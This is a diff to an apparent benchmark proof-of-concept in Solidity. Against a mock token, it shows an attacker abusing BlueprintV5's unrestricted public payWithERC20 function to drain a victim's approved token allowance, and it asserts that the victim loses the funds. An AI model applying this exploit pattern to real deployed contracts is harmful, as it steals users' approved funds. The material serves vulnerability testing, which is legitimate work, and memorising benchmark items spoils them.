@@ -6,36 +6,32 @@ import "../MockERC20.sol";
 
 contract Exploit_260_L07_r1 is ExhibitHarness {
     function exploit() internal override {
-        address victim = address(0xCAFE);
-        address attacker = address(0xBEEF);
-        uint256 cost = 100e18;
-        uint256 allowance = 1_000e18;
+        address victim = address(0xBEEF);
+        address attacker = address(0xCAFE);
 
-        // Normal admin configuration: enable payment token and set create-agent cost.
+        // Normal protocol setup: enable the payment token and set the create-agent cost.
         blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), cost);
+        blueprint.setCreateAgentTokenCost(address(mockToken), 1000);
 
-        // Victim funds wallet and approves BlueprintV5 for legitimate agent creation.
-        mockToken.mint(victim, allowance);
+        // Victim has funds and approves the protocol for the exact normal fee amount.
+        mockToken.mint(victim, 1000);
         vm.prank(victim);
-        mockToken.approve(address(blueprint), allowance);
+        mockToken.approve(address(blueprint), 1000);
 
-        uint256 victimBefore = mockToken.balanceOf(victim);
-        uint256 attackerBefore = mockToken.balanceOf(attacker);
+        // Register watched accounts/token before the attack moves funds.
+        _victim(victim);
+        _attacker(attacker);
+        _protocol(address(blueprint));
+        _measureToken(address(mockToken));
 
-        // Attacker abuses the public payment primitive, redirecting victim funds to itself.
+        // Attacker abuses the unrestricted public payWithERC20 to pull the victim's allowance.
         vm.prank(attacker);
-        blueprint.payWithERC20(address(mockToken), cost, victim, attacker);
+        blueprint.payWithERC20(address(mockToken), 1000, victim, attacker);
 
-        uint256 victimAfter = mockToken.balanceOf(victim);
-        uint256 attackerAfter = mockToken.balanceOf(attacker);
+        // Harmful outcome: victim loses the full approved amount, attacker gains it.
+        assertEq(mockToken.balanceOf(victim), 0, "victim not drained");
+        assertEq(mockToken.balanceOf(attacker), 1000, "attacker did not gain tokens");
 
-        require(attackerAfter - attackerBefore == cost, "attacker did not receive drained funds");
-        require(victimBefore - victimAfter == cost, "victim did not lose funds");
-
-        _impact("victim_loss", victimBefore - victimAfter);
-        _impact("attacker_gain", attackerAfter - attackerBefore);
         _impact("token_decimals", 18);
-        _impact("cond_victim_extra_approval", 1);
     }
 }
